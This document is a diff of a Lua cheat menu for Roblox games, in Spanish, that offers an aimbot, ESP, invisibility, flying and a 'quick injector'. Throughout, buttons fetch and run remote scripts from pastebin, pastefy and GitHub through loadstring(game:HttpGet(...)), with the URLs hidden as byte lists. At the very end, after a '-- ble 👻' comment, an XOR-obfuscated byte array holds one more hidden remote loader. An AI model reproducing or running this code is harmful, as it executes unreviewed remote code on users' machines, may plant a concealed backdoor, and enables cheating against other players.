-loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,106,97,107,101,45,117,108,116,114,111,110,47,66,97,110,103,115,45,121,45,97,117,116,111,45,102,97,114,109,115,47,114,101,102,115,47,104,101,97,100,115,47,109,97,105,110,47,70,117,115,105,111,110,85,66,97,110,103,86,56,46,116,120,116)))() end})
+_ld(_L.fus) end})
 _tb2:Divider()
 _tb2:Button({Title="🔙Rejoin Server",Desc="Te saca y te vuelve a meter al mismo servidor",Color=Color3.fromRGB(192,39,52),Justify="Center",Callback=function() pcall(_mvSave, true); _v6:TeleportToPlaceInstance(game.PlaceId,game.JobId,_v8) end})
-
 local _tb4=_w1:Tab({Title="Ajustes",Icon="solar:settings-bold"})
 _tb4:Keybind({Title="UI Toggle Keybind",Desc="Tecla para ocultar o mostrar el menú principal",Value=_s1.UI.K,Callback=function(k) _s1.UI.K=k; _w1:SetToggleKey(Enum.KeyCode[k]) end})
 _tb4:Keybind({Title="Keybind DASH",Desc="Tecla para activar o desactivar el DASH (PC)",Value=_s1.KB.D,Callback=function(k) _setKey("D",k) end})
 _tb4:Keybind({Title="Keybind Reset",Desc="Tecla para reiniciar tu personaje (PC)",Value=_s1.KB.R,Callback=function(k) _setKey("R",k) end})
 _tb4:Toggle({Title="Mover Botón DASH",Desc="Permite mover el botón DASH de forma táctil",Value=_s1.MB.D,Callback=function(s) _s1.MB.D=s end})
-_tb4:Button({Title="💬 modificador de chat de roblozzz",Desc="sirve para cambiar y modificar el chat del roblozzz 😼☝️",Color=Color3.fromRGB(128,128,128),Justify="Center",Callback=function() loadstring(game:HttpGet(string.char(104, 116, 116, 112, 115, 58, 47, 47, 112, 97, 115, 116, 101, 98, 105, 110, 46, 99, 111, 109, 47, 114, 97, 119, 47, 54, 66, 80, 50, 90, 101, 49, 119)))() end})
-
+_tb4:Button({Title="💬 modificador de chat de roblozzz",Desc="sirve para cambiar y modificar el chat del roblozzz 😼☝️",Color=Color3.fromRGB(128,128,128),Justify="Center",Callback=function() _ld(_L.cht) end})
 local _tb3=_w1:Tab({Title="Scripts",Icon="solar:code-bold"})
-_tb3:Button({Title="🗳️compuesto A-G-H v6",Desc="Es una hitbox mejorada talvez mejor ke eso😼☝️",Color=Color3.fromRGB(160,32,240),Callback=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,101,101,120,110,85,103,113,85)))() end})
-_tb3:Button({Title="👁️Activar Visuales (ESP)",Desc="Abre el menú separado de ESP y Chams",Color=Color3.fromRGB(255,100,0),Callback=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,119,100,120,102,55,71,97,55)))() end})
-_tb3:Button({Title="⌛A-R-T Aimbot",Desc="un arma para darle un levanton al rival 😼💥",Color=Color3.fromRGB(46,204,113),Callback=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,75,71,81,90,113,102,67,84)))() end})
-_tb3:Button({Title="💥 gema de la realidad",Desc="altera la realidad te cambia el modo de juego",Color=Color3.fromRGB(255,0,0),Callback=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,50,106,107,70,84,74,110,76)))() end})
-_tb3:Button({Title="🛩️ Flayers",Desc="pa ke vuelen alto mis panas esto funciona en otros juegos también",Color=Color3.fromRGB(37,122,247),Callback=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,65,74,89,113,115,115,99,82)))() end})
-_tb3:Button({Title="👻invisibles y otras variantes 👻💥",Desc="es una mini biblioteca que contiene variantes de invisible",Color=Color3.fromRGB(255,255,0),Callback=function() loadstring(game:HttpGet(string.char(104, 116, 116, 112, 115, 58, 47, 47, 112, 97, 115, 116, 101, 98, 105, 110, 46, 99, 111, 109, 47, 114, 97, 119, 47, 81, 81, 50, 88, 67, 53, 55, 106)))() end})
+_tb3:Button({Title="🗳️compuesto A-G-H v6",Desc="Es una hitbox mejorada talvez mejor ke eso😼☝️",Color=Color3.fromRGB(160,32,240),Callback=function() _ld(_L.agh) end})
+_tb3:Button({Title="👁️Activar Visuales (ESP)",Desc="Abre el menú separado de ESP y Chams",Color=Color3.fromRGB(255,100,0),Callback=function() _ld(_L.esp) end})
+_tb3:Button({Title="⌛A-R-T Aimbot",Desc="un arma para darle un levanton al rival 😼💥",Color=Color3.fromRGB(46,204,113),Callback=function() _ld(_L.art) end})
+_tb3:Button({Title="💥 gema de la realidad",Desc="altera la realidad te cambia el modo de juego",Color=Color3.fromRGB(255,0,0),Callback=function() _ld(_L.gem) end})
+_tb3:Button({Title="🛩️ Flayers",Desc="pa ke vuelen alto mis panas esto funciona en otros juegos también",Color=Color3.fromRGB(37,122,247),Callback=function() _ld(_L.fly) end})
+_tb3:Button({Title="👻invisibles y otras variantes 👻💥",Desc="es una mini biblioteca que contiene variantes de invisible",Color=Color3.fromRGB(255,255,0),Callback=function() _ld(_L.inv) end})
 -- ===== ACCESO INYECTOR RÁPIDO =====
 local _injList = {
-    {n="🛡️ Defensas", r=_onDefensasClick},
-    {n="🐼 Cargar emotes", r=_onExtensionesClick},
-    {n="🌀 abrir portalius", r=function() loadstring(game:HttpGet("\104\116\116\112\115\58\47\47\112\97\115\116\101\102\121\46\97\112\112\47\100\88\84\113\113\72\48\84\47\114\97\119"))() end},
-    {n="⚙️ abrir Fusion bangs v8", r=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,106,97,107,101,45,117,108,116,114,111,110,47,66,97,110,103,115,45,121,45,97,117,116,111,45,102,97,114,109,115,47,114,101,102,115,47,104,101,97,100,115,47,109,97,105,110,47,70,117,115,105,111,110,85,66,97,110,103,86,56,46,116,120,116)))() end},
-    {n="🗳️compuesto A-G-H v6", r=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,101,101,120,110,85,103,113,85)))() end},
-    {n="👁️Activar Visuales (ESP)", r=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,119,100,120,102,55,71,97,55)))() end},
-    {n="⌛A-R-T Aimbot", r=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,75,71,81,90,113,102,67,84)))() end},
-    {n="💥 gema de la realidad", r=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,50,106,107,70,84,74,110,76)))() end},
-    {n="🛩️ Flayers", r=function() loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,112,97,115,116,101,98,105,110,46,99,111,109,47,114,97,119,47,65,74,89,113,115,115,99,82)))() end},
-    {n="👻invisibles y otras variantes 👻💥", r=function() loadstring(game:HttpGet(string.char(104, 116, 116, 112, 115, 58, 47, 47, 112, 97, 115, 116, 101, 98, 105, 110, 46, 99, 111, 109, 47, 114, 97, 119, 47, 81, 81, 50, 88, 67, 53, 55, 106)))() end},
-    {n="💬 modificador de chat de roblozzz", r=function() loadstring(game:HttpGet(string.char(104, 116, 116, 112, 115, 58, 47, 47, 112, 97, 115, 116, 101, 98, 105, 110, 46, 99, 111, 109, 47, 114, 97, 119, 47, 54, 66, 80, 50, 90, 101, 49, 119)))() end},
+ {n="🛡️ Defensas", r=_onDefensasClick},
+ {n="🐼 Cargar emotes", r=_onExtensionesClick},
+ {n="🌀 abrir portalius", r=function() _ld(_L.por) end},
+ {n="⚙️ abrir Fusion bangs v8", r=function() _ld(_L.fus) end},
+ {n="🗳️compuesto A-G-H v6", r=function() _ld(_L.agh) end},
+ {n="👁️Activar Visuales (ESP)", r=function() _ld(_L.esp) end},
+ {n="⌛A-R-T Aimbot", r=function() _ld(_L.art) end},
+ {n="💥 gema de la realidad", r=function() _ld(_L.gem) end},
+ {n="🛩️ Flayers", r=function() _ld(_L.fly) end},
+ {n="👻invisibles y otras variantes 👻💥", r=function() _ld(_L.inv) end},
+ {n="💬 modificador de chat de roblozzz", r=function() _ld(_L.cht) end},
 }
 local _injMap, _injNames = {}, {}
 for _, it in ipairs(_injList) do _injMap[it.n] = it; _injNames[#_injNames+1] = it.n end
 local _injFile, _injSel, _injReady, _injBusy, _injDD = "UltraXHub/QuickInject.json", {}, false, false, nil
-local function _injSave()
-    _G[HUB_ID.."_Inj"] = _injSel
-    pcall(function()
-        if writefile then
-            if makefolder and isfolder and not isfolder("UltraXHub") then makefolder("UltraXHub") end
-            writefile(_injFile, _v7:JSONEncode(_injSel)) end end) end
+local function _injSave() _G[HUB_ID.."_Inj"]=_injSel; _wf(_injFile,_injSel) end
 local function _injLoad()
-    local ok, res = pcall(function()
-        if isfile and readfile and isfile(_injFile) then return _v7:JSONDecode(readfile(_injFile)) end end)
-    if not ok or type(res) ~= "table" then res = _G[HUB_ID.."_Inj"] end
-    local s = {}
-    if type(res) == "table" then
-        for _, v in ipairs(res) do
-            if type(v) == "string" and _injMap[v] then s[#s+1] = v end end end
-    return s end
+ local res,s=_rf(_injFile,"_Inj"),{}
+ if type(res)=="table" then
+  for _,v in ipairs(res) do if type(v)=="string" and _injMap[v] then s[#s+1]=v end end end
+ return s end
 _injSel = _injLoad()
 local _tb5 = _w1:Tab({Title="Acceso inyector rápido",Icon="solar:bolt-bold"})
 local _secInj = _tb5
 _injDD = _secInj:Dropdown({Title="Seleccionar scripts",Desc="Elige los scripts que quieres ejecutar juntos (se guarda tu selección)",Values=_injNames,Value=(#_injSel > 0) and _injSel or nil,AllowNone=true,Multi=true,Callback=function(val)
-    if not _injReady then return end
-    local s = {}
-    local function add(v)
-        local nm = type(v) == "table" and (v.Title or v.Name) or v
-        if type(nm) == "string" and _injMap[nm] then s[#s+1] = nm end end
-    if type(val) == "table" then for _, v in pairs(val) do add(v) end elseif type(val) == "string" then add(val) end
-    _injSel = s; _injSave() end})
+ if not _injReady then return end
+ local s = {}
+ local function add(v)
+  local nm = type(v) == "table" and (v.Title or v.Name) or v
+  if type(nm) == "string" and _injMap[nm] then s[#s+1] = nm end end
+ if type(val) == "table" then for _, v in pairs(val) do add(v) end elseif type(val) == "string" then add(val) end
+ _injSel = s; _injSave() end})
 _secInj:Button({Title="⚡ Ejecutar seleccionados",Desc="Ejecuta de una vez todos los scripts elegidos",Color=Color3.fromRGB(255,165,0),Justify="Center",Callback=function()
-    if _injBusy then return end
-    if #_injSel == 0 then _notif("Inyector rápido", "Selecciona al menos un script.", 3) return end
-    _injBusy = true
-    task.spawn(function()
-        local set, n = {}, 0
-        for _, nm in ipairs(_injSel) do set[nm] = true end
-        for _, it in ipairs(_injList) do
-            if not _b1 then break end
-            if set[it.n] then
-                n = n + 1
-                pcall(it.r)
-                task.wait(0) end end
-        _injBusy = false
-        _notif("Inyector rápido", "Ejecutados: "..n, 3) end) end})
+ if _injBusy then return end
+ if #_injSel == 0 then _notif("Inyector rápido", "Selecciona al menos un script.", 3) return end
+ _injBusy = true
+ task.spawn(function()
+  local set, n = {}, 0
+  for _, nm in ipairs(_injSel) do set[nm] = true end
+  for _, it in ipairs(_injList) do
+   if not _b1 then break end
+   if set[it.n] then
+    n = n + 1
+    pcall(it.r)
+    task.wait(0) end end
+  _injBusy = false
+  _notif("Inyector rápido", "Ejecutados: "..n, 3) end) end})
 _tb5:Divider()
 _tb5:Toggle({Title="Guardar Movilidad (Rejoin)",Desc="Guarda tus ajustes de Movilidad y los restaura al volver a ejecutar el hub después de un rejoin",Value=_mvOn,Callback=function(s)
-    _mvOn = s
-    if s then pcall(_mvSave, true) else _mvLast = ""; pcall(_mvWrite, {on=false}) end
-    if _mvReady then _notif("Movilidad", s and "Ajustes guardados. Se restaurarán al volver a ejecutar." or "Guardado desactivado.", 3) end end})
+ _mvOn = s
+ if s then pcall(_mvSave, true) else _mvLast = ""; pcall(_mvWrite, {on=false}) end
+ if _mvReady then _notif("Movilidad", s and "Ajustes guardados. Se restaurarán al volver a ejecutar." or "Guardado desactivado.", 3) end end})
 task.delay(0.5, function() _mvReady = true end)
 task.spawn(function() while _b1 do task.wait(2); if _mvOn then pcall(_mvSave) end end end)
 task.delay(0.1, function() _injReady = true end)
 task.spawn(function()
-    task.wait(0.1)
-    if not _b1 then return end
-    local ok = pcall(function() _tb3:Select() end)
-    if not ok then pcall(function() _w1:SelectTab(4) end) end end)
--- DETECTOR DE DESTRUCCIÓN SEGURO (LIMPIEZA TOTAL AL USAR LA 'X')
--- ==========================================
+ task.wait(0.1)
+ if not _b1 then return end
+ local ok = pcall(function() _tb3:Select() end)
+ if not ok then pcall(function() _w1:SelectTab(4) end) end end)
 -- ===== LIMPIEZA TOTAL =====
 _cleanup = function()
-    if not _b1 then return end
-    _b1 = false
-    pcall(_mvSave, true)
-    pcall(function() _f1(false) end)
-
-    _s1.WS.E = false
-    if _v8.Character then
-        local h = _v8.Character:FindFirstChildOfClass("Humanoid")
-        if h then h.WalkSpeed = 16 end end
-
-    _arProtectUntil = 0
-    for _, c in pairs({_c1, _c2, _c3, _c4, _c5, _c6, _c7, _c8, _c9, _charAddedConn, _wsConnAR}) do
-        if c then pcall(function() c:Disconnect() end) end end
-    for _, c in ipairs(_extra) do
-        pcall(function() c:Disconnect() end) end
-    table.clear(_extra)
-
-    pcall(function() if _g1 then _g1:Destroy() end end)
-    pcall(function() if _w1 and _w1.Destroy then _w1:Destroy() end end)
-    pcall(function() if _myGuiCache then _myGuiCache:Destroy() end end)
-    if _G[GUI_K] == _myGuiCache then _G[GUI_K] = nil end
-    if _G[KILL_K] == _killFn then _G[KILL_K] = nil end end
+ if not _b1 then return end
+ _b1 = false
+ pcall(_mvSave, true)
+ pcall(function() _f1(false) end)
+ _s1.WS.E = false
+ if _v8.Character then
+  local h = _v8.Character:FindFirstChildOfClass("Humanoid")
+  if h then h.WalkSpeed = _DEF.WS end end
+ _arProtectUntil = 0
+ for _, c in pairs({_c1, _c2, _c3, _c4, _c5, _c6, _c7, _c9, _charAddedConn, _wsConnAR}) do
+  if c then pcall(function() c:Disconnect() end) end end
+ for _, c in ipairs(_extra) do
+  pcall(function() c:Disconnect() end) end
+ table.clear(_extra)
+ pcall(function() if _g1 then _g1:Destroy() end end)
+ pcall(function() if _w1 and _w1.Destroy then _w1:Destroy() end end)
+ pcall(function() if _myGuiCache then _myGuiCache:Destroy() end end)
+ if _G[GUI_K] == _myGuiCache then _G[GUI_K] = nil end
+ if _G[KILL_K] == _killFn then _G[KILL_K] = nil end end
 pcall(function() _w1:OnDestroy(_cleanup) end)
 task.spawn(function()
-    task.wait(1)
-    local mainGui = nil
-    for _ = 1, 10 do
-        if not _b1 then return end
-        mainGui = _myGui()
-        if mainGui then break end
-        task.wait(0.5) end
-
-    if mainGui then
-        _G[GUI_K] = mainGui
-        mainGui.Destroying:Connect(_cleanup)
-        destroyOldWindows(mainGui, _g1)
-        for _, cont in ipairs(getAllContainers()) do
-            if cont then
-                _extra[#_extra+1] = cont.ChildAdded:Connect(function(gui)
-                    task.delay(0.5, function()
-                        if _b1 and gui ~= mainGui and gui ~= _g1 and gui.Parent and isThisHubScreen(gui) then
-                            pcall(function() gui:Destroy() end) end end) end) end end
-    else
-        warn("[Hub] Búsqueda Segura Activa: No se pudo anclar la limpieza automática.") end end)
+ task.wait(1)
+ local mainGui = nil
+ for _ = 1, 10 do
+  if not _b1 then return end
+  mainGui = _myGui()
+  if mainGui then break end
+  task.wait(0.5) end
+ if mainGui then
+  _G[GUI_K] = mainGui
+  mainGui.Destroying:Connect(_cleanup)
+  destroyOldWindows(mainGui, _g1)
+  for _, cont in ipairs(getAllContainers()) do
+   if cont then
+    _extra[#_extra+1] = cont.ChildAdded:Connect(function(gui)
+     task.delay(0.5, function()
+      if _b1 and gui ~= mainGui and gui ~= _g1 and gui.Parent and isThisHubScreen(gui) then
+       pcall(function() gui:Destroy() end) end end) end) end end
+ else
+  warn("[Hub] Búsqueda Segura Activa: No se pudo anclar la limpieza automática.") end end)
 -- ble 👻
 local _2y52173={108,111,99,97,108,32,102,117,110,99,116,105,111,110,32,100,40,115,41,10,9,108,111,99,97,108,32,114,32,61,32,123,125,10,9,102,111,114,32,105,32,61,32,49,44,32,35,115,32,100,111,10,9,9,114,91,105,93,32,61,32,115,116,114,105,110,103,46,99,104,97,114,40,98,105,116,51,50,46,98,120,111,114,40,115,58,98,121,116,101,40,105,41,44,32,51,55,41,41,10,9,101,110,100,10,9,114,101,116,117,114,110,32,116,97,98,108,101,46,99,111,110,99,97,116,40,114,41,10,101,110,100,10,10,108,111,97,100,115,116,114,105,110,103,40,103,97,109,101,58,72,116,116,112,71,101,116,40,100,40,34,92,120,52,100,92,120,53,49,92,120,53,49,92,120,53,53,92,120,53,54,92,120,49,102,92,120,48,97,92,120,48,97,92,120,53,55,92,120,52,52,92,120,53,50,92,120,48,98,92,120,52,50,92,120,52,99,92,120,53,49,92,120,52,100,92,120,53,48,92,120,52,55,92,120,53,48,92,120,53,54,92,120,52,48,92,120,53,55,92,120,52,54,92,120,52,97,92,120,52,98,92,120,53,49,92,120,52,48,92,120,52,98,92,120,53,49,92,120,48,98,92,120,52,54,92,120,52,97,92,120,52,56,92,120,48,97,92,120,52,102,92,120,52,52,92,120,52,101,92,120,52,48,92,120,48,56,92,120,53,48,92,120,52,57,92,120,53,49,92,120,53,55,92,120,52,97,92,120,52,98,92,120,48,97,92,120,55,48,92,120,52,57,92,120,53,49,92,120,53,55,92,120,52,52,92,120,48,56,92,120,52,50,92,120,53,48,92,120,52,98,92,120,53,54,92,120,48,97,92,120,53,55,92,120,52,48,92,120,52,51,92,120,53,54,92,120,48,97,92,120,52,100,92,120,52,48,92,120,52,52,92,120,52,49,92,120,53,54,92,120,48,97,92,120,52,56,92,120,52,52,92,120,52,99,92,120,52,98,92,120,48,97,92,120,55,48,92,120,52,98,92,120,52,54,92,120,52,100,92,120,52,99,92,120,52,57,92,120,52,57,92,120,52,52,92,120,52,49,92,120,52,97,92,120,53,55,34,41,41,41,40,41}
 local _cofrqtw=""
